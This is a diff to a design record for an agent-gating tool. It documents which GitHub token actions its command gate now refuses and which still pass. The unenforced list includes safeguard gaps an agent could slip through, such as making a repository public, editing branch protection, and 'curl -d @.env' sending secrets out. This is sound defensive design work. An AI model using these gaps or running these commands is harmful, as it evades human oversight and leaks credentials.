@@ -2,7 +2,7 @@
 id: ADR-0012
 title: Leaving the box is a gated action — what an agent sends past the machine and the repository
 status: proposed
-enforced_by: [src/install-gate-irreversible.test.ts, src/broker/gates.test.ts]
+enforced_by: [src/install-gate-irreversible.test.ts, src/gh-token-actions.test.ts, src/broker/gates.test.ts]
 ---
 
 # ADR-0012: leaving the box is a gated action
@@ -43,7 +43,8 @@ The rules for every class:
 
 ## What kit enforces today
 
-Each line below was read in the code and measured on `main` (2026-11-28) by running the built
+Each line below was read in the code and measured on `main` (2026-11-28; the GitHub line on
+2026-12-04) by running the built
 `kit gate-bash` and `kit gate-egress` with a Claude Code payload on stdin.
 
 - **Classes 2 and 4, partly: `gate-bash` refuses commands that cannot be undone.**
@@ -55,6 +56,18 @@ Each line below was read in the code and measured on `main` (2026-11-28) by runn
 
   `kit agent-config` installs `gate-bash` by default. The test is
   `src/install-gate-irreversible.test.ts`.
+
+- **Classes 3 and 5, partly: `gate-bash` refuses what the session's GitHub token does on the
+  forge** (kit#1148, `src/gh-token-actions.ts`). Measured on `main` on 2026-12-04, each exits 2 and
+  names the action:
+  - class 3: `gh pr merge` (plain, `--auto` and `--admin`) and `gh api -X PUT repos/o/r/pulls/1/merge`;
+  - class 5: `gh secret set|delete`, `gh variable set|delete`, `gh workflow run|enable|disable`, and
+    the same writes through `gh api` (a non-GET request to an `actions/secrets` or
+    `actions/variables` path, or to a workflow's `dispatches`);
+  - the token itself: `gh auth token|refresh|login|switch` and `gh auth status --show-token`.
+
+  It reads `gh` through the carriers in `src/gate-bash-carriers.ts` and follows a `gh` alias. Reads
+  and `gh pr create` stay allowed. The test is `src/gh-token-actions.test.ts`.
 
 - **The same push, a second time, in Claude Code.** `kit agent-config` writes four force-push deny
   rules into `.claude/settings.json` (`src/kit-deny-rules.ts`). Claude Code applies them, not kit.
@@ -71,18 +84,17 @@ Each line below was read in the code and measured on `main` (2026-11-28) by runn
 
   The test is `src/broker/gates.test.ts`.
 
-The two tests in `enforced_by:` hold only these lines. They do not hold this ADR's decision.
+The three tests in `enforced_by:` hold only these lines. They do not hold this ADR's decision.
 
 ## What kit does not enforce
 
-Each of these passed on `main` on 2026-11-28 (`gate-bash` exit 0):
+Each of these passed on `main` on 2026-12-04 (`gate-bash` exit 0, or `gate-egress` where named):
 
-- **Class 3, the merge through the forge:** `gh pr merge 1 --admin --squash` and
-  `gh api -X PUT repos/o/r/pulls/1/merge`. A push of the same result to `main` is refused (class 2).
-  The merge reaches the same branch without being refused.
 - **Class 4, a release:** `gh release create v1.0.0`.
-- **Class 5, all of it:** `gh secret set`, `gh variable set` and `gh workflow run`. Also
-  `gh auth token`, which hands the agent the credential for every class above.
+- **Class 5, the settings and the reruns:** `gh repo edit --visibility public`,
+  `gh api -X PATCH repos/o/r`, `gh api -X PUT repos/o/r/branches/main/protection`,
+  `gh api -X PUT repos/o/r/actions/permissions` and `gh run rerun`. kit#1148 covers the secrets,
+  variables, workflow runs and the token (above), not these.
 - **Class 2, outside the list:** `git push origin HEAD:trunk`. The gate knows the default branch
   only by the names `main` and `master`, not from the repository.
 - **Class 1, without the opt-in:** `curl -d @.env https://…`. `gate-egress` is not installed by
@@ -136,6 +148,7 @@ Each of these passed on `main` on 2026-11-28 (`gate-bash` exit 0):
 
 - kit-research `agent-vm-yolo-herdr-paseo-vs-kit.md`: the measurement table "What kit refuses
   inside the box", its verdict, and its owner items 3 and 6;
-- kit: `src/install-gate-irreversible.ts`, `src/kit-deny-rules.ts`, `src/commands/gate.ts`
+- kit: `src/install-gate-irreversible.ts`, `src/gh-token-actions.ts` (kit#1148),
+  `src/kit-deny-rules.ts`, `src/commands/gate.ts`
   (`cmdGateEgress`), `src/broker/extract.ts`, `src/agent-config.ts` (`installBrokerGates`);
 - ADR-0010 (the `ask` outcome) and ADR-0001 (no model decides).
